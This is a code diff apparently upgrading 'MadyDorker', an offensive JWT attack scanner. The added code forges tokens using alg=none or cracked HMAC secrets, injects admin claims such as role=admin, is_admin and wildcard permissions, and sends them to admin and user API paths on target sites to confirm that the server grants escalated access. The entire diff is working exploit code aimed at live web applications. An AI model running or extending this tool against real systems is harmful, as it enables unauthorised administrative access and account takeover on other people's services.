@@ -1,7 +1,13 @@
 """
-MadyDorker v7.1 — JWT (JSON Web Token) Attack Scanner
+MadyDorker v7.6 — JWT (JSON Web Token) Attack Scanner v2.0
 
-Tests for:
+v2.0 upgrades:
+  ▸ Forged-token auto-verification: forge token → send to auth endpoint → check response
+  ▸ Admin-escalation test: change role/sub claim → verify elevated access
+  ▸ New fields: severity, admin_escalated
+  ▸ Severity classification: critical/high/medium/low on every finding
+
+v1.0 features:
 - Algorithm confusion (RS256 → HS256)
 - None algorithm bypass
 - Weak HMAC secrets (dictionary attack)
@@ -9,6 +15,8 @@ Tests for:
 - JWK/JWKS spoofing
 - Token expiry bypass
 - Claim manipulation
+- ECDSA key confusion
+- jti replay detection
 """
 
 import asyncio
@@ -37,6 +45,9 @@ class JWTResult:
     forged_token: str = ""
     confidence: float = 0.0
     details: str = ""
+    severity: str = "high"
+    admin_escalated: bool = False
+    forged_verified: bool = False
 
 
 def _b64url_encode(data: bytes) -> str:
@@ -214,6 +225,62 @@ class JWTScanner:
                 )
                 if replay_result:
                     results.append(replay_result)
+
+            # ── v2.0: Classify severity on every finding ──
+            for r in results:
+                self.classify_severity(r)
+
+            # ── v2.0: Forged-token auto-verification ──
+            # For each result with a forged token, verify it's actually accepted
+            cracked_secret = None
+            for r in results:
+                if r.forged_token and not r.forged_verified:
+                    try:
+                        # Reconstruct the full forged token (results truncate it)
+                        # Re-forge based on technique
+                        if "weak secret" in r.technique.lower():
+                            # Extract secret from details
+                            import re as _re
+                            sec_match = _re.search(r"secret cracked: '([^']*)'", r.details)
+                            if sec_match:
+                                cracked_secret = sec_match.group(1)
+                                admin_p = payload.copy()
+                                admin_p["exp"] = int(time.time()) + 3600
+                                admin_p["role"] = "admin"
+                                full_forged = _forge_jwt_hs256(admin_p, cracked_secret)
+                            else:
+                                continue
+                        elif "none" in r.technique.lower():
+                            admin_p = payload.copy()
+                            admin_p["exp"] = int(time.time()) + 3600
+                            admin_p["role"] = "admin"
+                            full_forged = _forge_jwt_none(admin_p)
+                        else:
+                            continue
+
+                        verified, evidence = await self.verify_forged_token(
+                            url, session, jwt_token, full_forged,
+                        )
+                        if verified:
+                            r.forged_verified = True
+                            r.severity = "critical"
+                            r.details += f" | VERIFIED: {evidence}"
+                            logger.warning(f"[JWT] Forged token verified @ {url[:60]}")
+                    except Exception as e:
+                        logger.debug(f"JWT verify error: {e}")
+
+            # ── v2.0: Admin escalation test ──
+            if results:
+                try:
+                    admin_result = await self.test_admin_escalation(
+                        url, session, jwt_token, header, payload,
+                        cracked_secret=cracked_secret,
+                    )
+                    if admin_result:
+                        results.insert(0, admin_result)
+                        logger.warning(f"[JWT] Admin escalation confirmed @ {url[:60]}")
+                except Exception as e:
+                    logger.debug(f"JWT admin escalation error: {e}")
 
         return results
 
@@ -888,3 +955,249 @@ class JWTScanner:
                 logger.debug(f"RSA→HS256 forge attempt failed: {e}")
 
         return None
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: FORGED-TOKEN AUTO-VERIFICATION
+    # ═══════════════════════════════════════════════════════════════
+    #  After any successful forge, send the forged token to multiple
+    #  authenticated endpoints and verify the server actually accepts it
+    #  by comparing status codes and response bodies to the original.
+
+    _AUTH_TEST_PATHS = [
+        "/api/me", "/api/user", "/api/profile", "/api/account",
+        "/api/v1/me", "/api/v1/user", "/api/v1/profile",
+        "/user", "/profile", "/account", "/dashboard",
+        "/api/admin", "/admin", "/api/v1/admin",
+    ]
+
+    async def verify_forged_token(
+        self, url: str, session: aiohttp.ClientSession,
+        original_token: str, forged_token: str,
+    ) -> Tuple[bool, str]:
+        """Verify a forged token is actually accepted by auth endpoints.
+
+        Sends both original and forged tokens to common auth endpoints.
+        If the forged token gets the same or better access, it's confirmed.
+
+        Returns:
+            (verified: bool, evidence: str)
+        """
+        parsed = urlparse(url)
+        base = f"{parsed.scheme}://{parsed.netloc}"
+
+        # Test against the original URL first
+        test_urls = [url]
+        for path in self._AUTH_TEST_PATHS:
+            test_urls.append(f"{base}{path}")
+
+        for test_url in test_urls[:8]:
+            try:
+                # Send original token
+                orig_status, orig_len = await self._send_with_token(
+                    test_url, session, original_token
+                )
+                if not orig_status:
+                    continue
+
+                # Send forged token
+                forge_status, forge_len = await self._send_with_token(
+                    test_url, session, forged_token
+                )
+                if not forge_status:
+                    continue
+
+                # Case 1: Both succeed (forged works just as well)
+                if orig_status < 400 and forge_status < 400:
+                    return True, (
+                        f"Forged token accepted at {test_url}: "
+                        f"original={orig_status}({orig_len}B), "
+                        f"forged={forge_status}({forge_len}B)"
+                    )
+
+                # Case 2: Original fails but forged succeeds (escalation!)
+                if orig_status >= 400 and forge_status < 400:
+                    return True, (
+                        f"Forged token ESCALATED access at {test_url}: "
+                        f"original={orig_status}, forged={forge_status}"
+                    )
+
+                # Case 3: Both fail but forged gets different error (partial signal)
+                if (orig_status >= 400 and forge_status >= 400 and
+                        forge_status != orig_status):
+                    # Different error code means server processed the forged token differently
+                    pass  # Not definitive, continue checking
+
+            except Exception as e:
+                logger.debug(f"JWT verify error for {test_url}: {e}")
+
+        return False, ""
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: ADMIN ESCALATION TEST
+    # ═══════════════════════════════════════════════════════════════
+    #  Forge a token with admin claims and verify it grants elevated
+    #  access by checking admin-specific endpoints and response content.
+
+    _ADMIN_INDICATORS = re.compile(
+        r'(admin.?panel|manage.?users|admin.?settings|system.?config|'
+        r'delete.?user|user.?management|admin.?area|superadmin|'
+        r'role.*admin|"role"\s*:\s*"admin"|"is_admin"\s*:\s*true)',
+        re.I,
+    )
+
+    async def test_admin_escalation(
+        self, url: str, session: aiohttp.ClientSession,
+        original_token: str, header: dict, payload: dict,
+        cracked_secret: str = None,
+    ) -> Optional[JWTResult]:
+        """Forge a token with admin claims and verify escalated access.
+
+        If a weak secret was cracked or alg=none works, forge admin claims
+        (role=admin, sub=admin, is_admin=true) and check if the server
+        grants elevated privileges.
+
+        Returns a JWTResult with admin_escalated=True, or None.
+        """
+        # Build admin payload
+        admin_payload = payload.copy()
+        admin_payload["exp"] = int(time.time()) + 3600
+        # Escalate all known claim patterns
+        admin_payload["role"] = "admin"
+        admin_payload["admin"] = True
+        admin_payload["is_admin"] = True
+        if "sub" in admin_payload:
+            admin_payload["sub"] = "admin"
+        if "permissions" in admin_payload:
+            admin_payload["permissions"] = ["*"]
+        if "scope" in admin_payload:
+            admin_payload["scope"] = "admin"
+        if "groups" in admin_payload:
+            admin_payload["groups"] = ["admin", "superadmin"]
+
+        # Forge the token
+        if cracked_secret is not None:
+            forged = _forge_jwt_hs256(admin_payload, cracked_secret)
+        else:
+            forged = _forge_jwt_none(admin_payload)
+
+        # Baseline: check original token on admin paths
+        parsed = urlparse(url)
+        base = f"{parsed.scheme}://{parsed.netloc}"
+
+        admin_paths = [
+            f"{base}/api/admin", f"{base}/admin", f"{base}/api/v1/admin",
+            f"{base}/api/users", f"{base}/api/v1/users",
+            f"{base}/api/admin/users", f"{base}/dashboard",
+            url,  # also check the original URL
+        ]
+
+        for admin_url in admin_paths[:6]:
+            try:
+                # Send original token
+                orig_status, orig_len = await self._send_with_token(
+                    admin_url, session, original_token
+                )
+                # Send admin-forged token
+                forge_status, forge_len = await self._send_with_token(
+                    admin_url, session, forged
+                )
+
+                if not orig_status or not forge_status:
+                    continue
+
+                # Escalation confirmed: was blocked before, now allowed
+                if orig_status in (401, 403) and forge_status < 400:
+                    return JWTResult(
+                        url=admin_url,
+                        vulnerable=True,
+                        technique="JWT admin escalation (forged admin claims)",
+                        original_token=original_token[:50] + "...",
+                        forged_token=forged[:50] + "...",
+                        confidence=0.95,
+                        admin_escalated=True,
+                        forged_verified=True,
+                        severity="critical",
+                        details=(f"Admin access gained: {orig_status} → {forge_status} "
+                                 f"at {admin_url}"),
+                    )
+
+                # Both succeed but forged returns more content (admin data)
+                if forge_status < 400 and forge_len > orig_len * 1.3 and forge_len > 200:
+                    # Check for admin indicators in forged response
+                    try:
+                        async with self.semaphore:
+                            async with session.get(
+                                admin_url, ssl=False, proxy=self.proxy,
+                                headers={"Authorization": f"Bearer {forged}",
+                                         "User-Agent": self.user_agent},
+                                timeout=aiohttp.ClientTimeout(total=self.timeout),
+                            ) as resp:
+                                body = await resp.text(errors="ignore")
+                        admin_hits = len(self._ADMIN_INDICATORS.findall(body))
+                        if admin_hits > 0:
+                            return JWTResult(
+                                url=admin_url,
+                                vulnerable=True,
+                                technique="JWT admin escalation (admin content detected)",
+                                original_token=original_token[:50] + "...",
+                                forged_token=forged[:50] + "...",
+                                confidence=0.85,
+                                admin_escalated=True,
+                                forged_verified=True,
+                                severity="critical",
+                                details=(f"Forged admin token returned admin content "
+                                         f"({admin_hits} indicators) at {admin_url}"),
+                            )
+                    except Exception:
+                        pass
+
+            except Exception as e:
+                logger.debug(f"JWT admin escalation error: {e}")
+
+        return None
+
+    # ═══════════════════════════════════════════════════════════════
+    #   v2.0: SEVERITY CLASSIFICATION
+    # ═══════════════════════════════════════════════════════════════
+
+    @staticmethod
+    def classify_severity(result: 'JWTResult') -> str:
+        """Classify severity for a JWTResult.
+
+        Returns one of: critical, high, medium, low.
+        Mutates ``result.severity`` in-place and returns it.
+        """
+        technique_lower = result.technique.lower()
+
+        # Critical: admin escalation, forged accepted, algorithm confusion
+        if result.admin_escalated:
+            sev = "critical"
+        elif result.forged_verified:
+            sev = "critical"
+        elif "algorithm confusion" in technique_lower:
+            sev = "critical"
+        elif "rsa" in technique_lower and "hs256" in technique_lower:
+            sev = "critical"
+        elif "ecdsa" in technique_lower:
+            sev = "critical"
+        elif "weak secret" in technique_lower:
+            sev = "critical" if result.confidence >= 0.9 else "high"
+        # High: none alg, kid injection, jwk injection, claim tampering
+        elif "none" in technique_lower and "alg" in technique_lower:
+            sev = "high"
+        elif "kid" in technique_lower:
+            sev = "high"
+        elif "jwk" in technique_lower or "jku" in technique_lower:
+            sev = "high"
+        elif "claim" in technique_lower or "tampering" in technique_lower:
+            sev = "high"
+        # Medium: expired, replay
+        elif "expired" in technique_lower:
+            sev = "medium"
+        elif "replay" in technique_lower:
+            sev = "medium"
+        else:
+            sev = "high"
+
+        result.severity = sev
+        return sev
